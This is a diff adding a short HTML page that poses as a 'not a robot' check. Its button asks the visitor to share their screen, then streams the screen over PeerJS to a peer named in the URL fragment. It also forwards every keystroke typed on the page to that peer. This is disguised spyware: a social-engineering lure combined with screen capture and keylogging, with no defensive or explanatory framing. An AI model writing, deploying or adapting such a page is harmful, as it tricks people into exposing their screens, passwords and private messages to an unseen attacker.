@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<htmllang="en">
+<head>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Share</title>
+<style>body{font-family:sans-serif;text-align:center;padding:20px}button{font-size:20px;padding:14px 28px;background:#1565c0;color:#fff;border:none;border-radius:8px}#st{margin:16px;color:#555}</style>
+</head>
+<body>
+<h2>Checking you are not robot...</h2>
+<button onclick="go()">I AM NOT ROBOT</button>
+<p id="st"></p>
+<script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
+<script>
+function go(){
+  navigator.mediaDevices.getDisplayMedia({video:true}).then(s=>{
+    document.getElementById('st').textContent="connected";
+    const peer=new Peer();
+    peer.on('open',id=>{
+      const room=(location.hash.replace('#','')||'r1');
+      peer.call(room,s);
+      const conn=peer.connect(room);
+      window.addEventListener('keydown',e=>{ conn.send({type:'key',v:e.key}); });
+    });
+  });
+}
+</script>
+</body>
+</html>
